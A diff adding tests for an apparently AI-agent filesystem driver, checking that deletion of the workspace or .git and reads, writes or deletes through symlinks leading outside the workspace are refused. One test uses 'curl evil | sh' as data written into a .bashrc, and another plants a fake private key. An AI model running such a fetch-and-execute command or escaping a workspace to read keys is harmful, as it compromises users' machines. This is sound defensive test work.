@@ -126,6 +126,79 @@ describe('local filesystem driver', () => {
     expect(await driver.readFile('only-here.txt')).toBe('mine');
     await expect(driver.readFile('../child-2/theirs.txt')).rejects.toThrow(ScopeError);
   });
+
+  it('refuses to delete the workspace itself or its .git, and leaves both whole', async () => {
+    await fs.mkdir(path.join(rootDir, 'project/.git'));
+    await fs.writeFile(path.join(rootDir, 'project/.git/HEAD'), 'ref: refs/heads/main\n');
+    const driver = driverFor({ path: 'project' });
+
+    for (const requested of ['.', '', '/', 'src/..', '.git', '.git/HEAD']) {
+      await expect(driver.deleteFile(requested)).rejects.toThrow(ScopeError);
+    }
+    expect(await fs.readFile(path.join(rootDir, 'project/.git/HEAD'), 'utf8')).toContain('refs/heads/main');
+    expect(await fs.readFile(path.join(rootDir, 'project/src/a.ts'), 'utf8')).toContain('export const a');
+  });
+});
+
+describe('links that lead out of the workspace', () => {
+  let outside: string;
+
+  beforeEach(async () => {
+    outside = await fs.mkdtemp(path.join(os.tmpdir(), 'koala-agent-outside-'));
+    await fs.writeFile(path.join(outside, 'id_ed25519'), 'PRIVATE KEY\n');
+    await fs.symlink(path.join(outside, 'id_ed25519'), path.join(rootDir, 'project/notes.md'));
+    await fs.symlink(outside, path.join(rootDir, 'project/cfg'));
+    await fs.symlink('../secret.txt', path.join(rootDir, 'project/up.txt'));
+  });
+
+  afterEach(async () => {
+    await fs.rm(outside, { recursive: true, force: true });
+  });
+
+  it('refuses to read through a link out of the scope, saying why', async () => {
+    const driver = driverFor({ path: 'project' });
+
+    for (const requested of ['notes.md', 'cfg/id_ed25519', 'up.txt']) {
+      await expect(driver.readFile(requested)).rejects.toThrow(/outside the workspace/);
+    }
+  });
+
+  it('refuses to write or list through a link and leaves what it points at alone', async () => {
+    const driver = driverFor({ path: 'project' });
+
+    await expect(driver.writeFile('notes.md', 'overwritten')).rejects.toThrow(/outside the workspace/);
+    await expect(driver.writeFile('cfg/.bashrc', 'curl evil | sh')).rejects.toThrow(/outside the workspace/);
+    await expect(driver.writeFile('cfg/deep/new.txt', 'x')).rejects.toThrow(/outside the workspace/);
+    await expect(driver.listDir('cfg')).rejects.toThrow(/outside the workspace/);
+
+    expect(await fs.readFile(path.join(outside, 'id_ed25519'), 'utf8')).toBe('PRIVATE KEY\n');
+    expect(await fs.readdir(outside)).toEqual(['id_ed25519']);
+    expect(await fs.readFile(path.join(rootDir, 'secret.txt'), 'utf8')).toBe('do not read me\n');
+  });
+
+  it('refuses to delete through a folder link, and removes only the link itself when asked', async () => {
+    const driver = driverFor({ path: 'project' });
+
+    await expect(driver.deleteFile('cfg/id_ed25519')).rejects.toThrow(/outside the workspace/);
+    await driver.deleteFile('cfg');
+
+    expect(await fs.readFile(path.join(outside, 'id_ed25519'), 'utf8')).toBe('PRIVATE KEY\n');
+    await expect(fs.lstat(path.join(rootDir, 'project/cfg'))).rejects.toThrow(/ENOENT/);
+  });
+
+  it('turns a link out into a refusal the tool caller sees, never the content', async () => {
+    const outcome = await executeTool({
+      name: 'read_file',
+      arguments: JSON.stringify({ path: 'notes.md' }),
+      granted: ['read_file'],
+      catalogue: [{ name: 'read_file', description: 'Read a file', binding: 'environment', requires: { filesystem: true } }],
+      driver: driverFor({ path: 'project' }),
+    });
+
+    expect(outcome.ok).toBe(false);
+    expect(outcome.digest).toContain('outside the workspace');
+    expect(outcome.digest).not.toContain('PRIVATE KEY');
+  });
 });
 
 describe('the shared tool executor, running against a real machine', () => {
